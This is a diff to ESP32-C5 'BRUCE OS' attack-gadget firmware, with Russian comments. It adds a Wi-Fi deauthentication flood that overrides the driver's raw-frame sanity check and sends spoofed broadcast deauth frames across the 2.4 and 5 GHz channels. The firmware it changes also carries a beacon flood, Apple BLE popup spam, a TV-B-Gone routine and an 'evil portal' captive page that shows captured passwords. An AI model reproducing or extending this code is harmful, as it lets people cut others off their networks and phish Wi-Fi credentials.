@@ -5,6 +5,12 @@
 #include <Preferences.h>
 #include <NimBLEDevice.h>
 #include "esp_wifi.h"
+#include "esp_wifi_types.h"
+
+// --- МАГИЧЕСКАЯ ФУНКЦИЯ ДЛЯ РАЗБЛОКИРОВКИ ДЕАУТА ---
+extern "C" int ieee80211_raw_frame_sanity_check(int32_t arg, int32_t, int32_t) {
+    return 0; 
+}
 
 // --- ПИНЫ ESP32-C5 SUPERMINI ---
 #define IR_RX_PIN    1
@@ -58,18 +64,22 @@ const int TV_COUNT = sizeof(tvCodes) / sizeof(tvCodes[0]);
 bool beaconRunning = false;
 bool bleRunning = false;
 bool portalRunning = false;
+bool deauthRunning = false; // <--- НОВЫЙ ФЛАГ ДЕАУТА
+
 unsigned long packetCounter = 0;
 unsigned long lastBeaconTick = 0;
 unsigned long lastBleTick = 0;
+unsigned long lastDeauthTick = 0; // <--- ТАЙМЕР ДЕАУТА
+
 NimBLEAdvertising *pBleAdv = nullptr;
 
 // --- ГЕНЕРАТОР СЛУЧАЙНЫХ ИМЁН СЕТЕЙ ---
 String genRandomSsid(bool forPortal = false) {
-  const char charset[] = "0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZ";
+  const char charset[] = "0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz";
   const char* prefixesFlood[] = {"WiFi_", "Free_WiFi_", "Guest_", "Starlink_", "5G_Net_", "Router_"};
   const char* prefixesPortal[] = {"Free_WiFi_", "Guest_WiFi_", "Public_Hotspot_", "Metro_Free_", "Cafe_WiFi_"};
   String s = forPortal ? prefixesPortal[random(0, 5)] : prefixesFlood[random(0, 6)];
-  int len = forPortal ? 4 : 6;
+  int len = forPortal ? 4 : 8;
   for (int i = 0; i < len; i++) {
     s += charset[random(0, sizeof(charset) - 1)];
   }
@@ -103,6 +113,8 @@ void clearFlash() {
 void stopAllModes() {
   bool needRestoreAp = portalRunning;
   beaconRunning = false;
+  deauthRunning = false; // Останавливаем деаут
+  
   if (bleRunning) {
     if (pBleAdv) pBleAdv->stop();
     NimBLEDevice::deinit(false);
@@ -123,7 +135,7 @@ void stopAllModes() {
 void recordSignal() {
   stopAllModes();
   if (slotCount >= MAX_SLOTS) {
-    lastStatus = "PAMYAT POLNA [10/10]! OCHISTI SLOTY";
+    lastStatus = "PAMYAT POLNA [10/10]!";
     return;
   }
   IrReceiver.resume();
@@ -149,12 +161,12 @@ void recordSignal() {
       slotCount++;
       saveToFlash();
       IrReceiver.resume();
-      lastStatus = "SOHRANENO: " + String(slots[activeSlot].title) + " " + String(slots[activeSlot].sub);
+      lastStatus = "SOHRANENO: " + String(slots[activeSlot].title);
       return;
     }
     delay(20);
   }
-  lastStatus = "TAYMAUT 8s: PULT NE NAZHAT";
+  lastStatus = "TAYMAUT 8s";
 }
 
 void sendSignal(int idx) {
@@ -172,8 +184,9 @@ void runTvBGone() {
     else if (tvCodes[i].proto == 3) IrSender.sendSony(tvCodes[i].addr, tvCodes[i].cmd, 3, 12);
     delay(180);
   }
-  lastStatus = "TV-B-GONE: ATAKOVANO 10 BRENDOV TV!";
+  lastStatus = "TV-B-GONE: ATAKOVANO 10 TV!";
 }
+
 String scanWifiJson() {
   int n = WiFi.scanNetworks();
   String res = "[";
@@ -192,6 +205,7 @@ String scanWifiJson() {
   return res;
 }
 
+// --- HTML СТРАНИЦА ---
 String buildHtml() {
   String h = R"rawliteral(<!DOCTYPE html><html><head><meta charset='utf-8'>
 <meta name='viewport' content='width=device-width,initial-scale=1,maximum-scale=1'>
@@ -206,8 +220,6 @@ body{background:var(--bg);color:var(--txt);margin:0;padding:12px;max-width:520px
 .oled{background:#050811;border:2px solid #2b354f;border-radius:12px;padding:12px;margin:12px 0;box-shadow:inset 0 0 18px rgba(0,180,255,.15);}
 .oled-top{color:#ffd60a;font-size:12px;font-weight:bold;border-bottom:1px solid #1e2942;padding-bottom:6px;margin-bottom:8px;display:flex;justify-content:space-between;}
 .oled-body{color:#38bdf8;font-size:14px;font-weight:bold;min-height:38px;display:flex;align-items:center;gap:10px;}
-.fin{width:34px;height:24px;animation:swim 2.4s ease-in-out infinite;flex-shrink:0;}
-@keyframes swim{0%,100%{transform:translateX(0) rotate(-3deg);}50%{transform:translateX(8px) rotate(4deg);}}
 .grid{display:grid;grid-template-columns:1fr 1fr;gap:10px;margin:12px 0;}
 .tile{background:var(--card);border:1.5px solid #272730;border-radius:12px;padding:12px;text-align:left;color:var(--txt);text-decoration:none;display:flex;flex-direction:column;gap:6px;cursor:pointer;}
 .tile:active{transform:scale(.97);border-color:var(--pri);}
@@ -225,14 +237,13 @@ body{background:var(--bg);color:var(--txt);margin:0;padding:12px;max-width:520px
 </style></head><body>
 
 <div class='top'>
-  <div><h1>BRUCE OS</h1><div style='font-size:11px;font-weight:bold'>ESP32-C5 DUAL-BAND EDITION</div></div>
+  <div><h1>BRUCE OS</h1><div style='font-size:11px;font-weight:bold'>ESP32-C5 DUAL-BAND</div></div>
   <span class='badge'>2.4 + 5 GHz</span>
 </div>
 
 <div class='oled'>
   <div class='oled-top'><span>MODE: )rawliteral" + activeMode + R"rawliteral(</span><span>PKTS: <b id='pkts'>)rawliteral" + String(packetCounter) + R"rawliteral(</b></span></div>
   <div class='oled-body'>
-    <svg class='fin' viewBox='0 0 36 24'><path d='M2 22 C10 22, 16 12, 24 2 C22 10, 24 17, 34 22 Z' fill='#38bdf8'/></svg>
     <div>)rawliteral" + lastStatus + (portalPass.length() > 0 ? "<br><span style='color:#30d158'>PASS: " + portalPass + "</span>" : "") + R"rawliteral(</div>
   </div>
 </div>
@@ -244,15 +255,19 @@ body{background:var(--bg);color:var(--txt);margin:0;padding:12px;max-width:520px
   </div>
   <a class='tile )rawliteral" + String(beaconRunning ? "on" : "") + R"rawliteral(' href='/beacon'>
     <svg viewBox='0 0 24 24'><circle cx='12' cy='12' r='2'/><path d='M16.24 7.76a6 6 0 0 1 0 8.49m-8.48-.01a6 6 0 0 1 0-8.49m11.31-2.82a10 10 0 0 1 0 14.14m-14.14 0a10 10 0 0 1 0-14.14'/></svg>
-    <b>BEACON FLOOD</b><span>)rawliteral" + String(beaconRunning ? "ACTIVE (TAP STOP)" : "Raw 802.11 Random Flood") + R"rawliteral(</span>
+    <b>BEACON FLOOD</b><span>)rawliteral" + String(beaconRunning ? "ACTIVE (TAP STOP)" : "Raw 802.11 Flood") + R"rawliteral(</span>
+  </a>
+  <a class='tile )rawliteral" + String(deauthRunning ? "on" : "") + R"rawliteral(' href='/deauth'>
+    <svg viewBox='0 0 24 24'><path d='M18.36 6.64a9 9 0 1 1-12.73 0M12 2v10'/></svg>
+    <b>DEAUTH FLOOD</b><span>)rawliteral" + String(deauthRunning ? "ACTIVE (TAP STOP)" : "Deauth Attack") + R"rawliteral(</span>
   </a>
   <a class='tile )rawliteral" + String(bleRunning ? "on" : "") + R"rawliteral(' href='/ble'>
     <svg viewBox='0 0 24 24'><polyline points='6.5 6.5 17.5 17.5 12 23 12 1 17.5 6.5 6.5 17.5'/></svg>
-    <b>BLE SPAM</b><span>)rawliteral" + String(bleRunning ? "ACTIVE (TAP STOP)" : "iOS/Android Popup Spam") + R"rawliteral(</span>
+    <b>BLE SPAM</b><span>)rawliteral" + String(bleRunning ? "ACTIVE (TAP STOP)" : "iOS/Android Spam") + R"rawliteral(</span>
   </a>
   <a class='tile )rawliteral" + String(portalRunning ? "on" : "") + R"rawliteral(' href='/portal'>
     <svg viewBox='0 0 24 24'><rect x='3' y='11' width='18' height='11' rx='2'/><path d='M7 11V7a5 5 0 0 1 10 0v4'/></svg>
-    <b>EVIL PORTAL</b><span>)rawliteral" + String(portalRunning ? "ACTIVE: " + currentSsid : "Random Captive Portal") + R"rawliteral(</span>
+    <b>EVIL PORTAL</b><span>)rawliteral" + String(portalRunning ? "ACTIVE: " + currentSsid : "Captive Portal") + R"rawliteral(</span>
   </a>
 </div>
 
@@ -295,23 +310,21 @@ setInterval(function(){
 </script></body></html>)rawliteral";
   return h;
 }
-// Отправка сырого 802.11 Beacon-пакета (как в Bruce / Marauder)
+
 void sendRawBeacon(const char* ssid, uint8_t ch) {
   uint8_t packet[128] = {
-    0x80, 0x00, 0x00, 0x00,                         // Frame Control (Beacon) + Duration
-    0xff, 0xff, 0xff, 0xff, 0xff, 0xff,             // Destination: Broadcast
-    0xde, 0xad, 0xbe, 0xef, 0x00, 0x00,             // Source MAC (будет рандомным)
-    0xde, 0xad, 0xbe, 0xef, 0x00, 0x00,             // BSSID (будет рандомным)
-    0x00, 0x00,                                     // Sequence number
-    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, // Timestamp
-    0x64, 0x00,                                     // Beacon interval (100 TU)
-    0x31, 0x04,                                     // Capability info (ESS + Privacy)
-    0x00                                            // Tag 0: SSID parameter set
+    0x80, 0x00, 0x00, 0x00,
+    0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
+    0xde, 0xad, 0xbe, 0xef, 0x00, 0x00,
+    0xde, 0xad, 0xbe, 0xef, 0x00, 0x00,
+    0x00, 0x00,
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+    0x64, 0x00, 0x31, 0x04, 0x00
   };
 
   for (int i = 0; i < 6; i++) {
     uint8_t r = random(1, 254);
-    if (i == 0) r = (r & 0xFE) | 0x02; // Локально администрируемый unicast MAC
+    if (i == 0) r = (r & 0xFE) | 0x02;
     packet[10 + i] = r;
     packet[16 + i] = r;
   }
@@ -323,8 +336,8 @@ void sendRawBeacon(const char* ssid, uint8_t ch) {
 
   int pos = 38 + ssidLen;
   uint8_t tail[] = {
-    0x01, 0x08, 0x82, 0x84, 0x8b, 0x96, 0x24, 0x30, 0x48, 0x6c, // Supported rates
-    0x03, 0x01, ch                                              // DS Parameter Set (Channel)
+    0x01, 0x08, 0x82, 0x84, 0x8b, 0x96, 0x24, 0x30, 0x48, 0x6c,
+    0x03, 0x01, ch
   };
   memcpy(&packet[pos], tail, sizeof(tail));
   pos += sizeof(tail);
@@ -333,29 +346,65 @@ void sendRawBeacon(const char* ssid, uint8_t ch) {
   esp_wifi_80211_tx(WIFI_IF_AP, packet, pos, false);
 }
 
+// --- ОТПРАВКА DEAUTH КАДРА ---
+void sendDeauthFrame(uint8_t ch) {
+  uint8_t deauth_frame[26] = {
+    0xc0, 0x00, 0x3a, 0x01, // Frame Control, Duration
+    0xff, 0xff, 0xff, 0xff, 0xff, 0xff, // Destination (Broadcast)
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, // Source (fill random)
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, // BSSID (fill random)
+    0xf0, 0xff, 0x02, 0x00  // Seq, Reason Code
+  };
+
+  // Генерируем случайный MAC для источника и BSSID
+  for (int i = 0; i < 6; i++) {
+    uint8_t r = random(1, 254);
+    if (i == 0) r = (r & 0xFE) | 0x02;
+    deauth_frame[10 + i] = r; // Source
+    deauth_frame[16 + i] = r; // BSSID
+  }
+
+  esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+  esp_wifi_80211_tx(WIFI_IF_AP, deauth_frame, sizeof(deauth_frame), false);
+}
+
 void tickBackgroundModes() {
-  // 1. BEACON FLOOD: 25 случайных сетей в секунду без разрыва твоей AP
   if (beaconRunning && millis() - lastBeaconTick >= 40) {
     lastBeaconTick = millis();
     String rnd = genRandomSsid(false);
-    uint8_t ch = random(1, 12);
+    uint8_t ch = random(1, 13); // Бекон на 2.4ГГц (5ГГц сложнее для беконов)
     sendRawBeacon(rnd.c_str(), ch);
     packetCounter++;
   }
 
-  // 2. BLE SPAM: неблокирующая ротация устройств Apple + случайный MAC
+  // --- ЦИКЛ ДЕАУТА ---
+  if (deauthRunning && millis() - lastDeauthTick >= 5) {
+    lastDeauthTick = millis();
+    // Перебираем каналы: 1-13 (2.4G), затем 36, 40, 44... (5G)
+    static uint8_t ch = 1;
+    ch++;
+    if (ch > 13) {
+        ch = 36; // Переход на 5 ГГц
+    }
+    if (ch > 165) {
+        ch = 1; // Возврат на 2.4 ГГц
+    }
+    
+    sendDeauthFrame(ch);
+    packetCounter++;
+  }
+
   if (bleRunning && pBleAdv && millis() - lastBleTick >= 80) {
     lastBleTick = millis();
     pBleAdv->stop();
 
-    // Меняем случайный BLE адрес, чтобы iPhone не игнорировал повторные пакеты
     ble_addr_t randAddr;
     randAddr.type = BLE_ADDR_RANDOM;
     for (int i = 0; i < 6; i++) randAddr.val[i] = random(1, 254);
     randAddr.val[5] |= 0xC0;
     ble_hs_id_set_rnd(randAddr.val);
 
-    const uint8_t models[] = {0x0e, 0x02, 0x0a, 0x14, 0x0f, 0x06}; // AirPods Pro, AirPods, Max, Beats
+    const uint8_t models[] = {0x0e, 0x02, 0x0a, 0x14, 0x0f, 0x06};
     uint8_t appleData[] = {
       0x1e, 0xff, 0x4c, 0x00, 0x07, 0x19, 0x07, models[random(0, 6)],
       0x20, 0x75, 0xaa, 0x30, 0x01, 0x00, 0x00, 0x45,
@@ -369,7 +418,6 @@ void tickBackgroundModes() {
     packetCounter++;
   }
 
-  // 3. EVIL PORTAL DNS
   if (portalRunning) {
     dnsServer.processNextRequest();
   }
@@ -417,7 +465,6 @@ void setup() {
   });
   server.on("/login", sendCaptivePage);
 
-  // Системные проверки Captive Portal для Android, iOS и Windows (чтобы окно выпрыгивало само)
   server.on("/generate_204", sendCaptivePage);
   server.on("/gen_204", sendCaptivePage);
   server.on("/hotspot-detect.html", sendCaptivePage);
@@ -437,7 +484,23 @@ void setup() {
       packetCounter = 0;
       beaconRunning = true;
       activeMode = "BEACON FLOOD";
-      lastStatus = "802.11 FLOOD IDET! (TXD = STOP)";
+      lastStatus = "802.11 FLOOD IDET!";
+    }
+    server.sendHeader("Location", "/");
+    server.send(303);
+  });
+
+  // --- НОВЫЙ РОУТ ДЛЯ ДЕАУТА ---
+  server.on("/deauth", []() {
+    if (deauthRunning) {
+      stopAllModes();
+      lastStatus = "DEAUTH OSTANOVLEN";
+    } else {
+      stopAllModes();
+      packetCounter = 0;
+      deauthRunning = true;
+      activeMode = "DEAUTH FLOOD";
+      lastStatus = "DEAUTH FLOOD IDET!";
     }
     server.sendHeader("Location", "/");
     server.send(303);
@@ -455,7 +518,7 @@ void setup() {
       pBleAdv = NimBLEDevice::getAdvertising();
       bleRunning = true;
       activeMode = "BLE SPAM";
-      lastStatus = "APPLE/BLE POPUP SPAM IDET!";
+      lastStatus = "APPLE/BLE SPAM IDET!";
     }
     server.sendHeader("Location", "/");
     server.send(303);
@@ -527,7 +590,7 @@ void loop() {
   if (digitalRead(BTN_SEL) == LOW) {
     delay(40);
     if (digitalRead(BTN_SEL) == LOW) {
-      if (beaconRunning || portalRunning || bleRunning) {
+      if (beaconRunning || portalRunning || bleRunning || deauthRunning) { // Добавил deauthRunning
         stopAllModes();
         lastStatus = "REZHIM OSTANOVLEN KNOPKOY";
       } else {
